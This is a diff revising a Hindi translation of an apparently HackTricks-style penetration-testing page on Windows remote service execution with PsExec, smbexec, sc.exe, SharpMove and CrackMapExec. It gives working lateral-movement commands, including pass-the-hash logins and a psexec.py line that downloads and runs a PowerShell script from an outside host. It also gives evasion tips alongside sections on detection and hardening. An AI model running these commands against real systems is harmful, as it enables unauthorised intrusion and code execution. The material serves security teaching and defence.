@@ -1,28 +1,28 @@
-# रिमोट सर्विस एक्ज़ीक्यूशन (PsExec, WinExec, ScExec, SMBExec, SCMExec)
+# <span class="translation-source-anchor" id="remote-service-execution-psexec-winexec-scexec-smbexec-scmexec"></span>रिमोट सर्विस एक्ज़ीक्यूशन (PsExec, WinExec, ScExec, SMBExec, SCMExec)
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## ये कैसे काम करते हैं
+## <span class="translation-source-anchor" id="how-do-they-work"></span>ये कैसे काम करते हैं
 
-ये तकनीकें किसी टार्गेट होस्ट पर कमांड चलाने के लिए SMB/RPC के ज़रिए Windows Service Control Manager (SCM) का दूरस्थ रूप से दुरुपयोग करती हैं। Service Control Manager Remote Protocol (SCMR), किसी दूरस्थ कंप्यूटर पर Windows services को कॉन्फ़िगर और नियंत्रित करने के लिए RPC-आधारित इंटरफ़ेस है। पर्याप्त अनुमतियाँ होने पर, ऑपरेटर ऐसी service बना या फिर से कॉन्फ़िगर कर सकता है जिसके binary path में कोई कमांड हो, और फिर उस service को शुरू करके उसे दूरस्थ रूप से चला सकता है।<sup>[[5]](#references)</sup> आम तौर पर यह प्रक्रिया इस तरह होती है:
+ये तकनीकें लक्ष्य होस्ट पर कमांड चलाने के लिए SMB/RPC के ज़रिए दूरस्थ रूप से Windows Service Control Manager (SCM) का दुरुपयोग करती हैं। Service Control Manager Remote Protocol (SCMR), दूरस्थ कंप्यूटर पर Windows सेवाओं को कॉन्फ़िगर और नियंत्रित करने के लिए RPC-आधारित इंटरफ़ेस है। पर्याप्त अनुमतियों के साथ, ऑपरेटर ऐसी सेवा बना या फिर से कॉन्फ़िगर कर सकता है जिसके बाइनरी पाथ में कोई कमांड हो, और फिर उसे दूरस्थ रूप से चलाने के लिए सेवा शुरू कर सकता है।<sup>[[5]](#references)</sup> आम तौर पर प्रक्रिया यह होती है:
 
-1. SMB/RPC (TCP/445) के ज़रिए टार्गेट से authenticate करें; जब चुने गए variant को वहाँ कोई फ़ाइल रखने या output प्राप्त करने की ज़रूरत हो, तो ADMIN$ share का उपयोग करें।
-2. कोई executable कॉपी करें या ऐसी LOLBAS कमांड लाइन निर्दिष्ट करें जिसे service चलाएगी।
-3. SCM (MS-SCMR over \PIPE\svcctl) के ज़रिए दूरस्थ रूप से ऐसी service बनाएँ जो उस कमांड या binary की ओर इंगित करे।
-4. Payload चलाने के लिए service शुरू करें और, वैकल्पिक रूप से, named pipe के ज़रिए stdin/stdout प्राप्त करें।
-5. Service बंद करके सफ़ाई करें (service और वहाँ रखी गई सभी binaries को delete करें)।
+1. SMB/RPC (TCP/445) के ज़रिए लक्ष्य से प्रमाणित करें; अगर चुने गए वैरिएंट को फ़ाइल वहाँ रखने या आउटपुट प्राप्त करने की ज़रूरत हो, तो ADMIN$ शेयर का उपयोग करें।
+2. एक्ज़ीक्यूटेबल कॉपी करें या ऐसी LOLBAS कमांड लाइन निर्दिष्ट करें जिसे सेवा चलाएगी।
+3. उस कमांड या बाइनरी की ओर संकेत करने वाली सेवा, SCM (MS-SCMR के ज़रिए \PIPE\svcctl) के माध्यम से दूरस्थ रूप से बनाएँ।
+4. पेलोड चलाने के लिए सेवा शुरू करें और चाहें तो नामित पाइप के ज़रिए stdin/stdout कैप्चर करें।
+5. सेवा रोकें और सफ़ाई करें (सेवा तथा छोड़ी गई बाइनरी हटाएँ)।
 
-आवश्यकताएँ/पूर्वापेक्षाएँ:
-- टार्गेट पर Local Administrator (SeCreateServicePrivilege) या टार्गेट पर service बनाने के स्पष्ट अधिकार।
-- SMB (445) तक पहुँच हो और host firewall में Remote Service Management की अनुमति हो; जिन variants में फ़ाइल रखने या output प्राप्त करने के लिए ADMIN$ का उपयोग होता है, उनमें ADMIN$ उपलब्ध होना चाहिए।
-- UAC Remote Restrictions: local accounts के साथ, token filtering नेटवर्क पर admin access रोक सकता है, जब तक कि built-in Administrator का उपयोग न किया जाए या LocalAccountTokenFilterPolicy=1 सेट न हो।
-- Kerberos बनाम NTLM: hostname/FQDN का उपयोग करने से Kerberos सक्षम होता है; IP से कनेक्ट करने पर अक्सर NTLM का उपयोग होता है (और कड़े सुरक्षा वाले environments में इसे रोका जा सकता है)।
+Requirements/prereqs:
+- लक्ष्य पर स्थानीय प्रशासक (SeCreateServicePrivilege) या लक्ष्य पर सेवा बनाने के स्पष्ट अधिकार।
+- SMB (445) तक पहुँच होनी चाहिए और होस्ट फ़ायरवॉल से Remote Service Management की अनुमति होनी चाहिए; फ़ाइल रखने या आउटपुट प्राप्त करने के लिए ADMIN$ का उपयोग करने वाले वैरिएंट के लिए ADMIN$ उपलब्ध होना चाहिए।
+- UAC Remote Restrictions: स्थानीय खातों के साथ, टोकन फ़िल्टरिंग नेटवर्क पर व्यवस्थापक पहुँच रोक सकती है, जब तक कि अंतर्निहित Administrator खाते का उपयोग न हो या LocalAccountTokenFilterPolicy=1 सेट न हो।
+- Kerberos बनाम NTLM: होस्टनाम/FQDN का उपयोग करने पर Kerberos सक्षम होता है; IP से कनेक्ट करने पर अक्सर NTLM पर जाना पड़ता है (और सख़्त सुरक्षा वाले परिवेशों में इसे रोका जा सकता है)।
 
-अगर कोई service account निर्दिष्ट न किया जाए, तो `CreateService` `LocalSystem` का उपयोग करता है, जिसके पास स्थानीय स्तर पर व्यापक privileges होते हैं। इससे SCM execution सफल होने का गंभीर प्रभाव समझ में आता है। इससे अपने-आप UAC या Microsoft Defender बंद नहीं होते: कॉलर को अब भी दूरस्थ SCM अधिकार चाहिए, और endpoint controls service या payload की जाँच कर सकते हैं या उन्हें रोक सकते हैं।<sup>[[7]](#references)</sup><sup>[[8]](#references)</sup>
+अगर कोई सेवा खाता निर्दिष्ट नहीं है, तो `CreateService` `LocalSystem` का उपयोग करता है, जिसे स्थानीय स्तर पर व्यापक विशेषाधिकार प्राप्त होते हैं। यह सफल SCM एक्ज़ीक्यूशन के गंभीर प्रभाव को समझाता है। इससे UAC या Microsoft Defender अपने-आप बंद नहीं होते: कॉलर को अब भी दूरस्थ SCM अधिकारों की ज़रूरत होती है, और एंडपॉइंट नियंत्रण सेवा या पेलोड की जाँच कर सकते हैं या उन्हें रोक सकते हैं।<sup>[[7]](#references)</sup><sup>[[8]](#references)</sup>
 
-### sc.exe के ज़रिए Manual ScExec/WinExec
+### <span class="translation-source-anchor" id="manual-scexecwinexec-via-scexe"></span>sc.exe के ज़रिए मैन्युअल ScExec/WinExec
 
-नीचे service बनाने का एक न्यूनतम तरीका दिखाया गया है। Service image, वहाँ रखी गई EXE या cmd.exe अथवा powershell.exe जैसे किसी LOLBAS की हो सकती है।
+नीचे सेवा बनाने का एक न्यूनतम तरीका दिखाया गया है। सेवा इमेज, छोड़ी गई EXE या cmd.exe अथवा powershell.exe जैसे LOLBAS हो सकती है।
 
 ```cmd
 :: Execute a one-liner without dropping a binary
@@ -38,16 +38,16 @@ sc.exe \\TARGET delete HTSvc
 ```
 
 Notes:
-- गैर-service EXE शुरू करते समय timeout error आने की अपेक्षा करें; execution फिर भी होता है।
-- अधिक OPSEC-friendly बने रहने के लिए, fileless commands (cmd /c, powershell -enc) को प्राथमिकता दें या छोड़े गए artifacts हटा दें।
+- गैर-सेवा EXE शुरू करने पर टाइमआउट त्रुटि की अपेक्षा करें; एक्ज़ीक्यूशन फिर भी होता है।
+- OPSEC के लिहाज़ से अधिक सुरक्षित रहने के लिए, फ़ाइलरहित कमांड (cmd /c, powershell -enc) को प्राथमिकता दें या छोड़ी गई फ़ाइलें हटा दें।
 
-अधिक विस्तृत चरण यहाँ देखें: https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-2-psexec-and-services/<sup>[[3]](#references)</sup>
+अधिक विस्तृत चरण यहाँ पाएँ: https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-2-psexec-and-services/<sup>[[3]](#references)</sup>
 
-## टूलिंग और उदाहरण
+## <span class="translation-source-anchor" id="tooling-and-examples"></span>टूल और उदाहरण
 
-### Sysinternals PsExec.exe
+### <span class="translation-source-anchor" id="sysinternals-psexecexe"></span>सिसइंटर्नल्स PsExec.exe
 
-- क्लासिक admin tool, जो SMB का उपयोग करके ADMIN$ में PSEXESVC.exe डालता है, एक अस्थायी service (डिफ़ॉल्ट नाम PSEXESVC) इंस्टॉल करता है, और named pipes पर I/O को proxy करता है।
+- क्लासिक एडमिन टूल, जो SMB का उपयोग करके PSEXESVC.exe को ADMIN$ में कॉपी करता है, एक अस्थायी सेवा (डिफ़ॉल्ट नाम PSEXESVC) इंस्टॉल करता है और नामित पाइप के ज़रिए I/O को प्रॉक्सी करता है।
 - उपयोग के उदाहरण:<sup>[[1]](#references)</sup>
 
 ```cmd
@@ -61,18 +61,18 @@ PsExec64.exe -accepteula \\HOST -u DOMAIN\user -p 'Passw0rd!' cmd.exe /c whoami 
 PsExec64.exe -accepteula \\HOST -r WinSvc$ -s cmd.exe /c ipconfig
 ```
 
-- आप Sysinternals Live से WebDAV के माध्यम से सीधे चला सकते हैं:
+- आप WebDAV के ज़रिए सीधे Sysinternals Live से लॉन्च कर सकते हैं:
 
 ```cmd
 \\live.sysinternals.com\tools\PsExec64.exe -accepteula \\HOST -s cmd.exe /c whoami
 ```
 
 OPSEC
-- Service install/uninstall events छोड़ता है (Service name अक्सर PSEXESVC होता है, जब तक -r का उपयोग न किया जाए) और execution के दौरान C:\Windows\PSEXESVC.exe बनाता है।
+- सेवा इंस्टॉल/अनइंस्टॉल इवेंट दर्ज होते हैं (यदि -r का उपयोग न किया गया हो, तो सेवा का नाम अक्सर PSEXESVC होता है) और निष्पादन के दौरान C:\Windows\PSEXESVC.exe बनता है।
 
-### Impacket psexec.py (PsExec-like)
+### <span class="translation-source-anchor" id="impacket-psexecpy-psexec-like"></span>Impacket psexec.py (PsExec जैसा)
 
-- Embedded RemCom-like service का उपयोग करता है। ADMIN$ के ज़रिए एक transient service binary (आमतौर पर randomized name) डालता है, एक service बनाता है (डिफ़ॉल्ट रूप से अक्सर RemComSvc) और named pipe के ज़रिए I/O को proxy करता है।
+- इसमें RemCom जैसी एम्बेडेड सेवा का उपयोग होता है। ADMIN$ के ज़रिए एक अस्थायी सेवा बाइनरी (आमतौर पर रैंडम नाम वाली) कॉपी की जाती है, एक सेवा बनाई जाती है (डिफ़ॉल्ट नाम अक्सर RemComSvc होता है) और नामित पाइप के ज़रिए I/O को प्रॉक्सी किया जाता है।
 
 ```bash
 # Password auth
@@ -88,7 +88,7 @@ psexec.py -k -no-pass -dc-ip 10.0.0.10 DOMAIN/user@host.domain.local cmd.exe
 psexec.py -service-name HTSvc -codec utf-8 DOMAIN/user:Password@HOST powershell -nop -w hidden -c "iwr http://10.10.10.1/a.ps1|iex"
 ```
 
-Kali पर, Impacket के उदाहरण `/usr/share/doc/python3-impacket/examples/` में हो सकते हैं। यदि कोई पासवर्ड नहीं दिया जाता है, तो टूल पासवर्ड के लिए पूछता है। Impacket का `-k` NTLM के बजाय Kerberos authentication का अनुरोध करता है, और आमतौर पर वर्तमान credential cache या दिए गए credentials का उपयोग करता है।
+Kali पर, Impacket के उदाहरण `/usr/share/doc/python3-impacket/examples/` में हो सकते हैं। यदि पासवर्ड नहीं दिया जाता, तो टूल उसका संकेत देता है। Impacket का `-k` NTLM के बजाय Kerberos प्रमाणीकरण का अनुरोध करता है, जिसमें आमतौर पर मौजूदा क्रेडेंशियल कैश या दिए गए क्रेडेंशियल का उपयोग होता है।
 
 ```bash
 #If no password is provided, it will be prompted
@@ -98,82 +98,82 @@ psexec \\192.168.122.66 -u Administrator -p 123456Ww
 psexec \\192.168.122.66 -u Administrator -p '<password>' # Sysinternals PsExec password authentication
 ```
 
-आर्टिफैक्ट्स
-- C:\Windows\ में अस्थायी EXE (8 यादृच्छिक अक्षर)। ओवरराइड न किए जाने पर Service name का डिफ़ॉल्ट RemComSvc होता है।
+आर्टिफ़ैक्ट
+- C:\Windows\ में अस्थायी EXE (8 रैंडम अक्षर)। यदि इसे बदला न जाए, तो सेवा का डिफ़ॉल्ट नाम RemComSvc होता है।
 
 ### Impacket smbexec.py (SMBExec)
 
-- एक अस्थायी service बनाता है, जो cmd.exe को शुरू करती है और I/O के लिए named pipe का उपयोग करती है। आम तौर पर पूरा EXE payload ड्रॉप करने से बचता है; command execution अर्ध-इंटरैक्टिव होता है।
+- यह एक अस्थायी सेवा बनाता है, जो cmd.exe शुरू करती है और I/O के लिए नामित पाइप का उपयोग करती है। आमतौर पर पूरा EXE पेलोड कॉपी करने से बचता है; कमांड का निष्पादन अर्ध-इंटरैक्टिव होता है।
 
 ```bash
 smbexec.py DOMAIN/user:Password@HOST
 smbexec.py -hashes LMHASH:NTHASH DOMAIN/user@HOST
 ```
 
-### SharpLateral and SharpMove
+### <span class="translation-source-anchor" id="sharplateral-and-sharpmove"></span>SharpLateral और SharpMove
 
-- [SharpLateral](https://github.com/mertdas/SharpLateral) (C#) service-based exec सहित कई lateral movement methods लागू करता है।
+- [SharpLateral](https://github.com/mertdas/SharpLateral) (C#) सेवा-आधारित निष्पादन सहित, पार्श्व गति के कई तरीके लागू करता है।
 
 ```cmd
 SharpLateral.exe redexec HOSTNAME C:\\Users\\Administrator\\Desktop\\malware.exe.exe malware.exe ServiceName
 ```
 
-- [SharpMove](https://github.com/0xthirteen/SharpMove) SCM और Windows के कई अन्य mechanisms के ज़रिए authenticated remote execution को support करता है, जिसमें service modification/creation भी शामिल है।
+- [SharpMove](https://github.com/0xthirteen/SharpMove) SCM और Windows के कई अन्य तरीकों के ज़रिए प्रमाणीकृत रिमोट निष्पादन का समर्थन करता है, जिनमें सेवा में बदलाव/सेवा बनाना भी शामिल है।
 
 ```cmd
 SharpMove.exe action=modsvc computername=remote.host.local command="C:\windows\temp\payload.exe" amsi=true servicename=TestService
 SharpMove.exe action=startservice computername=remote.host.local servicename=TestService
 ```
 
-- आप अलग-अलग backends (psexec/smbexec/wmiexec) के जरिए execute करने के लिए CrackMapExec का भी उपयोग कर सकते हैं:
+- आप अलग-अलग बैकएंड (psexec/smbexec/wmiexec) के ज़रिए निष्पादन के लिए CrackMapExec का भी उपयोग कर सकते हैं:
 
 ```bash
 cme smb HOST -u USER -p PASS -x "whoami" --exec-method psexec
 cme smb HOST -u USER -H NTHASH -x "ipconfig /all" --exec-method smbexec
 ```
 
-#### SharpMove के साथ SCMExec
+#### <span class="translation-source-anchor" id="scmexec-with-sharpmove"></span>SharpMove के साथ SCMExec
 
-SCM action `WindowsDebug` नाम की एक service बनाता है और उसे remote host पर पहले से मौजूद payload की ओर इंगित करता है।<sup>[[6]](#references)</sup>
+SCM कार्रवाई `WindowsDebug` नाम की सेवा बनाती है और उसे रिमोट होस्ट पर पहले से मौजूद पेलोड की ओर इंगित करती है।<sup>[[6]](#references)</sup>
 
 ```powershell
 SharpMove.exe action=scm computername=remote.host.local command="C:\windows\temp\payload.exe" servicename=WindowsDebug amsi=true
 ```
 
-## OPSEC, पहचान और आर्टिफैक्ट
+## <span class="translation-source-anchor" id="opsec-detection-and-artifacts"></span>OPSEC, पहचान और आर्टिफ़ैक्ट
 
-PsExec जैसी तकनीकों का उपयोग करने पर आमतौर पर होस्ट/नेटवर्क पर दिखने वाले आर्टिफैक्ट:
-- उपयोग किए गए admin account के लिए target पर Security 4624 (Logon Type 3) और 4672 (Special Privileges)।
-- Security 5140/5145 File Share और File Share Detailed events, जिनमें ADMIN$ access और service binaries (जैसे PSEXESVC.exe या random 8-char .exe) को create/write करना दिखता है।
-- target पर service installation के लिए Service Control Manager से **System** 7045: PSEXESVC, RemComSvc या custom नाम (`-r` / `-service-name`)। इससे साबित होता है कि service install हुई थी, यह नहीं कि उसकी image चली थी। उपलब्ध होने पर timestamp और image path का process events या मेल खाने वाली service-image prefetch entry से मिलान करें।<sup>[[4]](#references)</sup>
-- services.exe या service image के लिए Sysmon 1 (Process Create), 3 (Network Connect), C:\Windows\ में 11 (File Create), और \\.\pipe\psexesvc, \\.\pipe\remcom_* या random equivalents जैसी pipes के लिए 17/18 (Pipe Created/Connected)।
-- Sysinternals EULA के लिए Registry आर्टिफैक्ट: operator host पर HKCU\Software\Sysinternals\PsExec\EulaAccepted=0x1 (अगर इसे suppress न किया गया हो)।
+PsExec जैसी तकनीकों का उपयोग करते समय होस्ट/नेटवर्क पर आम तौर पर दिखने वाले आर्टिफ़ैक्ट:
+- उपयोग किए गए एडमिन खाते के लिए लक्ष्य पर Security 4624 (Logon Type 3) और 4672 (Special Privileges)।
+- Security 5140/5145 File Share और File Share Detailed इवेंट, जिनमें ADMIN$ तक पहुँचने और सेवा बाइनरी (जैसे PSEXESVC.exe या 8 रैंडम अक्षरों वाला .exe) बनाने/लिखने का विवरण होता है।
+- लक्ष्य पर सेवा इंस्टॉल होने के लिए Service Control Manager से **System** 7045: जैसे PSEXESVC, RemComSvc या कस्टम नाम (`-r` / `-service-name`)। इससे साबित होता है कि सेवा इंस्टॉल हुई थी, यह नहीं कि उसकी इमेज चली थी। उपलब्ध होने पर इसके टाइमस्टैम्प और इमेज पाथ का मिलान प्रोसेस इवेंट या मेल खाने वाली सर्विस-इमेज प्रीफ़ेच प्रविष्टि से करें।<sup>[[4]](#references)</sup>
+- Sysmon 1 (Process Create) के लिए services.exe या सर्विस इमेज, 3 (Network Connect), C:\Windows\ में 11 (File Create), 17/18 (Pipe Created/Connected)—जैसे \\.\pipe\psexesvc, \\.\pipe\remcom_*, या इनके रैंडमाइज़ किए गए समकक्ष।
+- Sysinternals EULA के लिए रजिस्ट्री आर्टिफैक्ट: ऑपरेटर होस्ट पर HKCU\Software\Sysinternals\PsExec\EulaAccepted=0x1 (यदि दबाया न गया हो)।
 
-खोज के सुझाव
-- ऐसे service installs पर alert करें जिनके ImagePath में cmd.exe /c, powershell.exe या TEMP locations हों।
-- ऐसी process creations खोजें जिनमें ParentImage C:\Windows\PSEXESVC.exe हो, या services.exe के ऐसे child हों जो LOCAL SYSTEM के रूप में shells चला रहे हों।
-- -stdin/-stdout/-stderr पर खत्म होने वाली named pipes या PsExec clone के जाने-पहचाने pipe names को flag करें।
+खोज के विचार
+- ऐसे सर्विस इंस्टॉल पर अलर्ट करें जिनमें ImagePath में cmd.exe /c, powershell.exe या TEMP लोकेशन शामिल हों।
+- उन प्रोसेस निर्माणों की तलाश करें जिनमें ParentImage C:\Windows\PSEXESVC.exe हो, या services.exe के ऐसे चाइल्ड हों जो LOCAL SYSTEM के रूप में शेल चला रहे हों।
+- -stdin/-stdout/-stderr पर समाप्त होने वाले नामित पाइप या PsExec क्लोन के प्रसिद्ध पाइप नामों को फ़्लैग करें।
 
-## आम समस्याओं का निवारण
-- Services बनाते समय Access is denied (5): संभवतः उपयोगकर्ता वास्तव में local admin नहीं है, local accounts के लिए UAC remote restrictions लागू हैं, या EDR service binary path पर tampering protection कर रहा है।
-- Network path was not found (53) या कनेक्ट नहीं हो सका: firewall SMB/RPC को रोक रहा है या admin shares disabled हैं।
-- Kerberos विफल होता है लेकिन NTLM blocked है: hostname/FQDN (IP नहीं) से connect करें, सही SPNs सुनिश्चित करें, या Impacket इस्तेमाल करते समय tickets के साथ -k/-no-pass दें।
-- Service start timeout हो जाता है, लेकिन payload चल चुका होता है: अगर यह असली service binary नहीं है तो यह अपेक्षित है; output को file में capture करें या live I/O के लिए smbexec इस्तेमाल करें।
+## <span class="translation-source-anchor" id="troubleshooting-common-failures"></span>आम समस्याओं का निवारण
+- सर्विस बनाते समय Access is denied (5): आप वास्तव में लोकल एडमिन नहीं हैं, लोकल खातों के लिए UAC रिमोट प्रतिबंध लागू हैं, या सर्विस बाइनरी पाथ पर EDR की छेड़छाड़-सुरक्षा सक्रिय है।
+- `The network path was not found (53)` या ADMIN$ से कनेक्ट नहीं हो सका: फ़ायरवॉल SMB/RPC को ब्लॉक कर रहा है या एडमिन शेयर अक्षम हैं।
+- Kerberos विफल होता है, लेकिन NTLM ब्लॉक है: IP के बजाय होस्टनेम/FQDN से कनेक्ट करें, सही SPN सुनिश्चित करें, या Impacket इस्तेमाल करते समय टिकटों के साथ -k/-no-pass दें।
+- सर्विस शुरू होने का समय समाप्त हो जाता है, लेकिन पेलोड चल चुका होता है: यदि यह असली सर्विस बाइनरी नहीं है, तो यह अपेक्षित है; आउटपुट को फ़ाइल में कैप्चर करें या लाइव I/O के लिए smbexec का उपयोग करें।
 
-## Hardening संबंधी नोट्स
-- Windows 11 24H2 और Windows Server 2025 में outbound connections के लिए (और Windows 11 में inbound connections के लिए) SMB signing डिफ़ॉल्ट रूप से आवश्यक है। इससे वैध creds के साथ PsExec का सामान्य उपयोग नहीं रुकता, लेकिन unsigned SMB relay abuse रुकता है और signing को support न करने वाले devices पर असर पड़ सकता है।<sup>[[2]](#references)</sup>
-- नया SMB client NTLM blocking (Windows 11 24H2/Server 2025) IP से या non-Kerberos servers से connect करते समय NTLM fallback रोक सकता है। Hardened environments में इससे NTLM-आधारित PsExec/SMBExec काम नहीं करेगा; Kerberos (hostname/FQDN) इस्तेमाल करें या ज़रूरत होने पर exceptions configure करें।<sup>[[2]](#references)</sup>
-- न्यूनतम विशेषाधिकार का सिद्धांत: local admin membership कम से कम रखें, Just-in-Time/Just-Enough Admin को प्राथमिकता दें, LAPS लागू करें, और 7045 service installs की निगरानी करें/उन पर alert करें।
+## <span class="translation-source-anchor" id="hardening-notes"></span>सुरक्षा मज़बूत करने संबंधी नोट
+- Windows 11 24H2 और Windows Server 2025 में डिफ़ॉल्ट रूप से आउटबाउंड (और Windows 11 में इनबाउंड) कनेक्शन के लिए SMB साइनिंग आवश्यक है। इससे वैध क्रेडेंशियल के साथ PsExec का वैध उपयोग प्रभावित नहीं होता, लेकिन बिना हस्ताक्षर वाले SMB रिले दुरुपयोग को रोका जाता है और उन डिवाइस पर असर पड़ सकता है जो साइनिंग का समर्थन नहीं करते।<sup>[[2]](#references)</sup>
+- नया SMB क्लाइंट NTLM ब्लॉक (Windows 11 24H2/Server 2025) IP या गैर-Kerberos सर्वर से कनेक्ट करते समय NTLM फ़ॉलबैक को रोक सकता है। मज़बूत सुरक्षा वाले परिवेशों में इससे NTLM-आधारित PsExec/SMBExec काम नहीं करेगा; Kerberos (होस्टनेम/FQDN) का उपयोग करें या वैध आवश्यकता होने पर अपवाद कॉन्फ़िगर करें।<sup>[[2]](#references)</sup>
+- न्यूनतम विशेषाधिकार का सिद्धांत: लोकल एडमिन सदस्यता कम से कम रखें, Just-in-Time/Just-Enough Admin को प्राथमिकता दें, LAPS लागू करें, और 7045 सर्विस इंस्टॉल पर निगरानी/अलर्ट करें।
 
-## यह भी देखें
+## <span class="translation-source-anchor" id="see-also"></span>यह भी देखें
 
-- WMI-आधारित remote exec (अक्सर अधिक fileless):
+- WMI-आधारित रिमोट निष्पादन (अक्सर अधिक फ़ाइलरहित):
 
 {{#ref}}
 ./wmiexec.md
 {{#endref}}
 
-- WinRM-आधारित remote exec:
+- WinRM-आधारित रिमोट निष्पादन:
 
 {{#ref}}
 ./winrm.md
@@ -182,12 +182,12 @@ PsExec जैसी तकनीकों का उपयोग करने �
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
 - [1] [PsExec - Sysinternals | Microsoft Learn](https://learn.microsoft.com/sysinternals/downloads/psexec)
-- [2] [Windows Server 2025 और Windows 11 में SMB security hardening](https://techcommunity.microsoft.com/blog/filecab/smb-security-hardening-in-windows-server-2025--windows-11/4226591)
-- [3] [Windows Boxes पर कब्ज़ा करने के लिए Credentials का उपयोग - भाग 2 (PSExec और Services)](https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-2-psexec-and-services/)
-- [4] [Microsoft – system event logs का उपयोग करके अप्रत्याशित reboots का निवारण](https://learn.microsoft.com/en-us/troubleshoot/windows-server/performance/troubleshoot-unexpected-reboots-system-event-logs)
+- [2] [Windows Server 2025 और Windows 11 में SMB सुरक्षा मज़बूत करना](https://techcommunity.microsoft.com/blog/filecab/smb-security-hardening-in-windows-server-2025--windows-11/4226591)
+- [3] [क्रेडेंशियल का उपयोग करके Windows मशीनों पर नियंत्रण पाना - भाग 2 (PSExec और Services)](https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-2-psexec-and-services/)
+- [4] [Microsoft – सिस्टम इवेंट लॉग का उपयोग करके अनपेक्षित रीबूट का निवारण](https://learn.microsoft.com/en-us/troubleshoot/windows-server/performance/troubleshoot-unexpected-reboots-system-event-logs)
 - [5] [Microsoft Open Specifications - Service Control Manager Remote Protocol का अवलोकन](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-scmr/d5bd5712-fa64-44bf-9433-3651f6a5ce97)
 - [6] [GitHub - SharpMove](https://github.com/0xthirteen/SharpMove)
-- [7] [Microsoft Learn - LocalSystem account](https://learn.microsoft.com/en-us/windows/win32/services/localsystem-account)
-- [8] [Microsoft Learn - `CreateService` function](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicea)
+- [7] [Microsoft Learn - LocalSystem खाता](https://learn.microsoft.com/en-us/windows/win32/services/localsystem-account)
+- [8] [Microsoft Learn - `CreateService` फ़ंक्शन](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicea)
 
 {{#include ../../banners/hacktricks-training.md}}
